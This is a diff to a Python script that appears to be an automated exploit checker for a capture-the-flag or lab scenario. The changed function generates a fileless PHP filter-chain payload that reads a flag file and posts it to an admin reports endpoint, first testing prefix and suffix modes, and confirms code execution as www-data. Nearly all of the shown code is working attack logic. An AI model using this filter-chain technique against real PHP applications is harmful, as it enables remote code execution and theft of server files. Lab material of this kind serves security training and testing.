@@ -282,23 +282,40 @@ def create_admin_through_browser_review(
 
 def obtain_web_identity_flag(admin: requests.Session) -> None:
     probe_code = "<?php echo 'GUARDIAN_FILTER_CHAIN_OK'; ?>"
-    probe_chain = generate_wrap_chain("/dev/null", prefix=probe_code)
-    probe = subprocess.run(
-        ["php", "-d", "allow_url_include=1", "-r", "include(getenv('GUARDIAN_FILTER_CHAIN'));"],
-        capture_output=True,
-        text=True,
-        timeout=30,
-        env={**os.environ, "GUARDIAN_FILTER_CHAIN": probe_chain},
-        check=False,
-    )
-    check(
-        probe.returncode == 0 and "GUARDIAN_FILTER_CHAIN_OK" in probe.stdout,
-        "generated PHP filter chain executes under the target PHP 8.1 runtime",
-    )
+    candidates = [
+        ("prefix", generate_wrap_chain("/dev/null", prefix=probe_code)),
+        ("suffix", generate_wrap_chain("/dev/null", suffix=probe_code)),
+    ]
+    selected_mode = None
+    for mode, candidate in candidates:
+        probe = subprocess.run(
+            ["php", "-d", "allow_url_include=1", "-r", "include(getenv('GUARDIAN_FILTER_CHAIN'));"],
+            capture_output=True,
+            text=True,
+            timeout=30,
+            env={**os.environ, "GUARDIAN_FILTER_CHAIN": candidate},
+            check=False,
+        )
+        if probe.returncode == 0 and "GUARDIAN_FILTER_CHAIN_OK" in probe.stdout:
+            selected_mode = mode
+            break
+        print("DEBUG: php_filter_probe_mode=" + mode, flush=True)
+        print("DEBUG: php_filter_probe_returncode=" + str(probe.returncode), flush=True)
+        print("DEBUG: php_filter_probe_stdout=" + probe.stdout[-1000:], flush=True)
+        print("DEBUG: php_filter_probe_stderr=" + probe.stderr[-1600:], flush=True)
+        print("DEBUG: php_filter_probe_chain_length=" + str(len(candidate)), flush=True)
+    if selected_mode is None:
+        raise SystemExit("FAIL: generated PHP filter chain does not execute under PHP 8.1")
+
     php_code = "<?php echo file_get_contents('/var/lib/guardian/flags/web.txt'); ?>"
-    chain = generate_wrap_chain("/dev/null", prefix=php_code)
-    check(chain.startswith("php://filter/") and "resource=/dev/null" in chain,
-          "independent attacker generates a fileless PHP filter-chain payload")
+    if selected_mode == "prefix":
+        chain = generate_wrap_chain("/dev/null", prefix=php_code)
+    else:
+        chain = generate_wrap_chain("/dev/null", suffix=php_code)
+    check(
+        chain.startswith("php://filter/") and "resource=/dev/null" in chain,
+        "independent attacker generates a fileless PHP filter-chain payload",
+    )
     response = admin.post(
         PORTAL + "/admin/reports.php",
         data={"report": chain},
@@ -308,10 +325,10 @@ def obtain_web_identity_flag(admin: requests.Session) -> None:
         print("DEBUG: report_status=" + str(response.status_code), flush=True)
         print("DEBUG: report_url=" + response.url, flush=True)
         print("DEBUG: report_body=" + response.text[-1800:], flush=True)
+        print("DEBUG: filter_chain_mode=" + selected_mode, flush=True)
         print("DEBUG: filter_chain_length=" + str(len(chain)), flush=True)
         raise SystemExit("FAIL: PHP filter-chain include did not return the exact Web Flag")
     check(True, "PHP filter-chain include executes as www-data and returns the exact Web Flag")
-
 
 def main() -> None:
     server = start_beacon()
